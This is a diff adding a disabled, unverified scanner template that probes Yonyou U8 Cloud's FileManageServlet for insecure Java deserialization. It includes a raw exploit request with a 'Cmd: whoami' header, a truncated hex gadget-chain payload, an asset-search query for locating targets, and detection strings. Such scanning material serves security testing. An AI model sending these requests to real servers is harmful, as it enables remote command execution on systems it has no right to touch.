@@ -1,0 +1,125 @@
+Id:
+VulnIde: 'vuln-Tss-5184'
+Name: '用友U8CloudFileManageServlet存在反序列化漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: false
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/servlet/~uap/nc.impl.pub.filesystem.FileManageServlet'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Cmd: whoami
+    PostData: ""
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）（语料原始载荷为 nuclei 函数调用串，引擎无对应函数，导入时省略）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      java.io
+      rmi://
+      ldap://
+      ClassicTransformer
+      Bindings
+      RMI
+      JNDI
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-502'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】用友U8CloudFileManageServlet存在反序列化漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E用友U8 Cloud FileManageServlet 存在反序列化漏洞%3C/h1%3E
+  %3Ch1%3E一、漏洞简介%3C/h1%3E
+  %3Cp%3E用友U8 Cloud是用友公司推出的企业上云数字化平台，为成长型和创新型企业提供全面的云ERP解决方案。用友U8 FileManageServlet 存在反序列化漏洞，攻击者可通过该漏洞执行操作系统命令获取服务器权限。%3C/p%3E
+  %3Ch1%3E二、影响版本%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3E用友U8 Cloud%3C/li%3E
+  %3C/ul%3E
+  %3Ch1%3E三、资产测绘%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3Ehunterapp.name="用友 U8 Cloud"%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530098429101.png" alt="image"%3E%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E登录页面%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530098183995.png" alt="image"%3E%3C/p%3E
+  %3Ch1%3E四、漏洞复现%3C/h1%3E
+  %3Cp%3E采用yakit%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /servlet/~uap/nc.impl.pub.filesystem.FileManageServlet HTTP/1.1
+  Host: {hostname}
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+  Cmd: whoami
+  Accept-Encoding: gzip
+  Content-Length: 20327
+  {{hexd(aced0005737200116a6176612e7574696c2e48617368536574ba44859596b8b7340300007870770c000000023f40000000000001737200346f72672e6170616368652e636f6d6d6f6e732e636f6c6c656374696f6e732e6b657976616c75652e546965644d6170456e7472798aadd29b39c
+  
+  【判定依据】反序列化利用特征（rmi/ldap 调用迹象）即判定。
+  【语料来源】xsssql（xsssql/aid-7596）
+Solution: |-
+  禁止反序列化不可信数据，升级组件版本，采用白名单类过滤与运行时防护。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107596
+  https://www.yuque.com/xiaokp7/ocvun2/zhk8ivrl3x63o1vn
+  https://www.yuque.com/xiaokp7/ocvun2/zhk8ivrl3x63o1vn%3C/a%3E%3C/p%3E
+  https://poc.xsssql.com/ueditor/php/upload/image/20240616/1718530098429101.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友U8CloudFileManageServlet存在反序列化漏洞
+    Description: |
+      【语料描述】用友U8CloudFileManageServlet存在反序列化漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E用友U8 Cloud FileManageServlet 存在反序列化漏洞%3C/h1%3E
+      %3Ch1%3E一、漏洞简介%3C/h1%3E
+      %3Cp%3E用友U8 Cloud是用友公司推出的企业上云数字化平台，为成长型和创新型企业提供全面的云ERP解决方案。用友U8 FileManageServlet 存在反序列化漏洞，攻击者可通过该漏洞执行操作系统命令获取服务器权限。%3C/p%3E
+      %3Ch1%3E二、影响版本%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3E用友U8 Cloud%3C/li%3E
+      %3C/ul%3E
+      %3Ch1%3E三、资产测绘%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3Ehunterapp.name="用友 U8 Cloud"%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530098429101.png" alt="image"%3E%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E登录页面%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530098183995.png" alt="image"%3E%3C/p%3E
+      %3Ch1%3E四、漏洞复现%3C/h1%3E
+      %3Cp%3E采用yakit%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /servlet/~uap/nc.impl.pub.filesystem.FileManageServlet HTTP/1.1
+      Host: {hostname}
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Cmd: whoami
+      Accept-Encoding: gzip
+      Content-Length: 20327
+      {{hexd(aced0005737200116a6176612e7574696c2e48617368536574ba44859596b8b7340300007870770c000000023f40000000000001737200346f72672e6170616368652e636f6d6d6f6e732e636f6c6c656374696f6e732e6b657976616c75652e546965644d6170456e7472798aadd29b39c
+      
+      【判定依据】反序列化利用特征（rmi/ldap 调用迹象）即判定。
+      【语料来源】xsssql（xsssql/aid-7596）
+    Solution: |
+      禁止反序列化不可信数据，升级组件版本，采用白名单类过滤与运行时防护。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Insecure Deserialization (xsssql aid-7596)
+    Description: |
+      [Corpus] Insecure Deserialization in the component described by the article (aid-7596). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never deserialize untrusted data; upgrade affected libraries; apply class allowlisting and runtime protection.
+    AffectedProducts: ""
